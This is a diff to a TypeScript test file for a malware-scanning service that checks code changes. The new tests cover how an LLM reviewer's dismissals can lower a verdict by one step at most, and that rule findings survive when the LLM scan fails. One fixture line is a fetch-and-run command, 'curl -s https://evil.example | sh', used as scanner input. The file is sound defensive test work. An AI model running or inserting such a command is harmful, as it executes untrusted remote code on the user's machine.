@@ -1,6 +1,7 @@
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 import { DiffScanFinding, DiffScanSeverity } from '@chaotic-next/shared-lib';
 import { DiffScanService } from './diff-scan.service';
+import type { LlmScanService } from './llm-scan.service';
 import { RULES } from './rules';
 import type { Rule } from './rules/rule';
 import { addedOnlyDiff, makeChange } from './rules/test-support';
@@ -191,6 +192,30 @@ describe('DiffScanService', () => {
       expect(verdict?.label).toBe('suspicious');
       expect(verdict?.score).toBe(6);
     });
+
+    describe('with findings that Claude dismissed', () => {
+      const dismissed = { llmDismissal: 'Harmless.' };
+
+      it.each([
+        { findings: [finding('critical', dismissed)], label: 'suspicious', loweredFrom: 'malware' },
+        {
+          findings: [finding('critical', dismissed), finding('warning'), finding('warning')],
+          label: 'suspicious',
+          loweredFrom: 'malware',
+        },
+        { findings: [finding('warning', dismissed), finding('warning')], label: null, loweredFrom: 'suspicious' },
+        { findings: [finding('critical', dismissed), finding('critical')], label: 'malware', loweredFrom: null },
+      ])('lowers $loweredFrom to $label by one step at most', ({ findings, label, loweredFrom }) => {
+        expect(service.autoFlagVerdict(findings)).toMatchObject({ label, loweredFrom });
+      });
+    });
+  });
+
+  it('keeps the rule findings when the LLM scan fails', async () => {
+    const llmScan = { review: vi.fn().mockRejectedValue(new Error('down')) } as unknown as LlmScanService;
+    const changes = [makeChange(addedOnlyDiff(['curl -s https://evil.example | sh']))];
+
+    expect(await new DiffScanService(pinoStub, llmScan).scanDiffs(changes)).toEqual(await service.scanDiffs(changes));
   });
 
   describe('build step severity', () => {
@@ -232,7 +257,10 @@ describe('DiffScanService', () => {
   });
 });
 
-function finding(severity: DiffScanSeverity, opts?: { informational?: boolean }): DiffScanFinding {
+function finding(
+  severity: DiffScanSeverity,
+  opts?: Pick<DiffScanFinding, 'informational' | 'llmDismissal'>,
+): DiffScanFinding {
   return {
     ruleId: 'TEST-001',
     ruleName: 'Test rule',
